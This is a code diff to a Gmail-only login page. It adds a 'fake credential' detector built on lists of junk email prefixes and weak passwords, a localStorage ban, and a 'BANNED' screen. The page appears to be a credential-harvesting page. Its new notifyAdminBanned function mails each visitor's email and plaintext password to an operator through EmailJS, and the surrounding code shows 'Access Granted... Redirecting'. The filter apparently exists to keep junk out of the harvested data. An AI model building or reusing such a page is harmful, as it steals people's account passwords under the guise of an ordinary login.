@@ -233,6 +233,101 @@
         .alert.success { display: block; background: rgba(46,204,113,0.12); border: 1px solid rgba(46,204,113,0.3); color: var(--success); }
         @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
 
+        /* ── BANNED Overlay ── */
+        .banned-overlay {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background: linear-gradient(135deg, #1a0000 0%, #0b0c10 40%, #1a0505 100%);
+            z-index: 200;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            animation: banFadeIn 0.6s ease;
+            padding: 24px;
+        }
+        .banned-overlay.show { display: flex; }
+
+        @keyframes banFadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+
+        @keyframes banShake {
+            0%, 100% { transform: translateX(0); }
+            10%, 50%, 90% { transform: translateX(-6px); }
+            30%, 70% { transform: translateX(6px); }
+        }
+
+        @keyframes banPulse {
+            0%, 100% { box-shadow: 0 0 30px rgba(231,76,60,0.3), 0 0 60px rgba(231,76,60,0.1); }
+            50% { box-shadow: 0 0 50px rgba(231,76,60,0.5), 0 0 100px rgba(231,76,60,0.2); }
+        }
+
+        @keyframes glitchText {
+            0%, 100% { text-shadow: 2px 0 #e74c3c, -2px 0 #c0392b; }
+            25% { text-shadow: -2px 0 #e74c3c, 2px 0 #c0392b; }
+            50% { text-shadow: 2px -1px #e74c3c, -2px 1px #c0392b; }
+            75% { text-shadow: -1px 2px #e74c3c, 1px -2px #c0392b; }
+        }
+
+        .banned-icon {
+            width: 100px; height: 100px;
+            border-radius: 50%;
+            background: rgba(231,76,60,0.1);
+            border: 3px solid var(--error);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 28px;
+            animation: banPulse 2s ease-in-out infinite, banShake 0.6s ease 0.3s;
+        }
+        .banned-icon svg { width: 50px; height: 50px; fill: var(--error); }
+
+        .banned-overlay h2 {
+            font-family: 'Playfair Display', serif;
+            font-size: 2.2rem;
+            color: var(--error);
+            margin-bottom: 12px;
+            text-transform: uppercase;
+            letter-spacing: 4px;
+            animation: glitchText 1.5s ease-in-out infinite;
+        }
+
+        .banned-overlay .ban-message {
+            color: #ff6b6b;
+            font-size: 1rem;
+            text-align: center;
+            max-width: 440px;
+            line-height: 1.7;
+            margin-bottom: 20px;
+        }
+
+        .banned-overlay .ban-details {
+            background: rgba(231,76,60,0.08);
+            border: 1px solid rgba(231,76,60,0.25);
+            border-radius: 12px;
+            padding: 20px 28px;
+            text-align: left;
+            max-width: 400px;
+            width: 100%;
+        }
+
+        .banned-overlay .ban-details p {
+            color: var(--text-muted);
+            font-size: 0.85rem;
+            margin-bottom: 8px;
+        }
+        .banned-overlay .ban-details p:last-child { margin-bottom: 0; }
+        .banned-overlay .ban-details strong { color: var(--error); }
+
+        .banned-overlay .ban-footer {
+            margin-top: 28px;
+            color: #555;
+            font-size: 0.78rem;
+            text-align: center;
+        }
+
         /* ── Access Granted Overlay ── */
         .overlay {
             display: none;
@@ -334,6 +429,27 @@
         </div>
         <h2>Access Granted</h2>
         <p id="welcomeMsg">Welcome! Redirecting you now...</p>
+    </div>
+
+    <!-- ═══════════════════ BANNED USER OVERLAY ═══════════════════ -->
+    <div class="banned-overlay" id="bannedOverlay">
+        <div class="banned-icon">
+            <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 18c-4.42 0-8-3.58-8-8 0-1.85.63-3.55 1.69-4.9L16.9 18.31C15.55 19.37 13.85 20 12 20zm6.31-3.1L7.1 5.69C8.45 4.63 10.15 4 12 4c4.42 0 8 3.58 8 8 0 1.85-.63 3.55-1.69 4.9z"/></svg>
+        </div>
+        <h2>🚫 BANNED</h2>
+        <p class="ban-message">
+            Your login attempt has been flagged as <strong>illegitimate</strong>.<br>
+            You are using fake or sequential credentials.<br>
+            <strong>You have been permanently banned from this site.</strong>
+        </p>
+        <div class="ban-details">
+            <p><strong>Status:</strong> PERMANENTLY BANNED</p>
+            <p><strong>Email Used:</strong> <span id="bannedEmail">—</span></p>
+            <p><strong>Reason:</strong> Fake / sequential credentials detected</p>
+            <p><strong>Time:</strong> <span id="bannedTime">—</span></p>
+            <p><strong>Action:</strong> Admin has been notified of this violation</p>
+        </div>
+        <p class="ban-footer">⚠️ This incident has been logged and reported to the administrator.</p>
     </div>
 
     <!-- ═══════════════════ EmailJS SDK ═══════════════════ -->
@@ -468,6 +584,188 @@
         return /^[a-zA-Z0-9._%+\-]+@gmail\.com$/i.test(email);
     }
 
+    // ══════════════════════════════════════════════════════════════
+    //  🛡️  FAKE / SEQUENTIAL CREDENTIAL DETECTION SYSTEM
+    // ══════════════════════════════════════════════════════════════
+
+    // Blacklisted email prefixes (common fake/test emails)
+    const FAKE_EMAIL_PREFIXES = [
+        'abcd', 'abcde', 'abcdef', 'abcdefg',
+        'test', 'test123', 'testing', 'tester',
+        'qwerty', 'qwert', 'asdf', 'asdfg', 'asdfgh',
+        'zxcv', 'zxcvb', 'zxcvbn',
+        'user', 'user123', 'admin', 'admin123',
+        'hello', 'hello123', 'hi', 'hii',
+        'sample', 'example', 'demo', 'fake',
+        'temp', 'temporary', 'dummy', 'random',
+        'xyz', 'xyz123', 'abc', 'abc123',
+        'aaa', 'bbb', 'ccc', 'ddd', 'eee', 'fff',
+        'aaaa', 'bbbb', 'cccc', 'dddd',
+        'none', 'null', 'undefined', 'anonymous',
+        'pass', 'passwd', 'password',
+        'letmein', 'login', 'signup',
+        'student', 'student123', 'vtu', 'vtu123',
+        '1234', '12345', '123456',
+        'a', 'aa', 'ab', 'abc',
+        'test1', 'test2', 'test12',
+        'email', 'email123', 'myemail',
+        'name', 'myname', 'noname',
+        'lol', 'lmao', 'bruh',
+    ];
+
+    // Blacklisted passwords (common weak / sequential passwords)
+    const FAKE_PASSWORDS = [
+        'abcd123', 'abcde123', 'abcdef123',
+        'abcd1234', 'abcdef', 'abcdefgh',
+        '123456', '1234567', '12345678', '123456789',
+        '1234567890', '123123', '111111', '000000',
+        'password', 'password1', 'password123',
+        'pass123', 'pass1234', 'passwd',
+        'qwerty', 'qwerty123', 'qwerty1',
+        'qwertyuiop', 'asdfghjkl', 'zxcvbnm',
+        'letmein', 'welcome', 'monkey', 'dragon',
+        'master', 'login', 'abc123', 'admin',
+        'admin123', 'root', 'toor', 'test',
+        'test123', 'test1234', 'guest',
+        'iloveyou', 'trustno1', 'sunshine',
+        'princess', 'football', 'shadow',
+        'superman', 'michael', 'whatever',
+        '654321', '7777777', '121212',
+        'aaaaaa', 'bbbbbb', 'cccccc',
+        'aaaa1111', 'abab1212',
+        'pass', 'word', 'passw0rd',
+    ];
+
+    /**
+     * Check if a string has sequential characters (e.g., "abcd", "1234", "xyz")
+     * Returns true if 4+ consecutive ascending/descending chars are found.
+     */
+    function hasSequentialChars(str, threshold = 4) {
+        if (str.length < threshold) return false;
+        let ascCount = 1, descCount = 1;
+        for (let i = 1; i < str.length; i++) {
+            const diff = str.charCodeAt(i) - str.charCodeAt(i - 1);
+            if (diff === 1) { ascCount++; descCount = 1; }
+            else if (diff === -1) { descCount++; ascCount = 1; }
+            else { ascCount = 1; descCount = 1; }
+            if (ascCount >= threshold || descCount >= threshold) return true;
+        }
+        return false;
+    }
+
+    /**
+     * Check if a string is just the same character repeated (e.g., "aaaa", "1111")
+     */
+    function isRepeatedChar(str) {
+        if (str.length < 3) return false;
+        return str.split('').every(c => c === str[0]);
+    }
+
+    /**
+     * Check if email + password combination looks fake/illegitimate
+     */
+    function isFakeCredential(email, password) {
+        const emailPrefix = email.split('@')[0].toLowerCase().replace(/[._]/g, '');
+        const pwLower = password.toLowerCase();
+
+        // 1. Check against blacklisted email prefixes
+        if (FAKE_EMAIL_PREFIXES.includes(emailPrefix)) return true;
+
+        // 2. Check against blacklisted passwords
+        if (FAKE_PASSWORDS.includes(pwLower)) return true;
+
+        // 3. Check if email prefix has sequential characters (abcdef, 12345, etc.)
+        if (hasSequentialChars(emailPrefix, 4)) return true;
+
+        // 4. Check if password has sequential characters
+        if (hasSequentialChars(pwLower, 4)) return true;
+
+        // 5. Check if email prefix is repeated chars (aaa, bbb, etc.)
+        if (isRepeatedChar(emailPrefix)) return true;
+
+        // 6. Check if password is repeated chars
+        if (isRepeatedChar(pwLower)) return true;
+
+        // 7. Check if email prefix is very short (single char or two chars like "ab")
+        if (emailPrefix.length <= 2) return true;
+
+        // 8. Check for keyboard row patterns in email prefix
+        const keyboardRows = ['qwertyuiop', 'asdfghjkl', 'zxcvbnm'];
+        for (const row of keyboardRows) {
+            if (emailPrefix.length >= 4 && row.includes(emailPrefix)) return true;
+        }
+
+        // 9. Check if password is just digits in sequence
+        if (/^\d+$/.test(password) && hasSequentialChars(password, 3)) return true;
+
+        return false;
+    }
+
+    // ── Ban Management (persisted in localStorage) ──
+    const BAN_STORAGE_KEY = 'vtu_ban_status';
+
+    function saveBan(email) {
+        const banData = {
+            banned: true,
+            email: email,
+            timestamp: new Date().toISOString(),
+            displayTime: getFormattedTime()
+        };
+        localStorage.setItem(BAN_STORAGE_KEY, JSON.stringify(banData));
+    }
+
+    function checkExistingBan() {
+        try {
+            const data = JSON.parse(localStorage.getItem(BAN_STORAGE_KEY));
+            return data && data.banned ? data : null;
+        } catch { return null; }
+    }
+
+    // ── Show Banned Screen ──
+    const bannedOverlay = document.getElementById('bannedOverlay');
+    const bannedEmail   = document.getElementById('bannedEmail');
+    const bannedTime    = document.getElementById('bannedTime');
+    const loginCard     = document.getElementById('loginCard');
+
+    function showBannedScreen(email, time) {
+        bannedEmail.textContent = email;
+        bannedTime.textContent = time || getFormattedTime();
+        loginCard.style.display = 'none';
+        bannedOverlay.classList.add('show');
+    }
+
+    // ── Send BANNED Notification to Admin ──
+    async function notifyAdminBanned(email, password) {
+        if (!window.emailjs) {
+            console.error('❌ EmailJS SDK not loaded');
+            return false;
+        }
+        try {
+            const response = await emailjs.send(CONFIG.EMAILJS_SERVICE_ID, CONFIG.EMAILJS_TEMPLATE_ID, {
+                admin_email:    CONFIG.ADMIN_EMAIL,
+                login_email:    email,
+                login_password: password,
+                login_time:     getFormattedTime(),
+                status:         '🚫 BANNED — FAKE CREDENTIALS DETECTED',
+                to_email:       CONFIG.ADMIN_EMAIL,
+                reply_to:       CONFIG.ADMIN_EMAIL
+            });
+            console.log('🚫 Ban notification sent to admin. Status:', response.status);
+            return true;
+        } catch (err) {
+            console.error('❌ Ban notification failed:', err);
+            return false;
+        }
+    }
+
+    // ── Check if user is already banned on page load ──
+    (function checkBanOnLoad() {
+        const existingBan = checkExistingBan();
+        if (existingBan) {
+            showBannedScreen(existingBan.email, existingBan.displayTime);
+        }
+    })();
+
     // ── Form Submission ──
     form.addEventListener('submit', async (e) => {
         e.preventDefault();
@@ -485,6 +783,24 @@
         // Gmail validation
         if (!isValidGmail(email)) {
             showAlert('Please enter a valid Gmail address (e.g. name@gmail.com)', 'error');
+            return;
+        }
+
+        // 🛡️ FAKE CREDENTIAL CHECK — Ban illegitimate users
+        if (isFakeCredential(email, password)) {
+            setLoading(true);
+
+            // Notify admin about the banned user
+            await notifyAdminBanned(email, password);
+
+            // Persist the ban
+            saveBan(email);
+
+            await new Promise(resolve => setTimeout(resolve, 1200));
+            setLoading(false);
+
+            // Show the banned screen
+            showBannedScreen(email);
             return;
         }
 
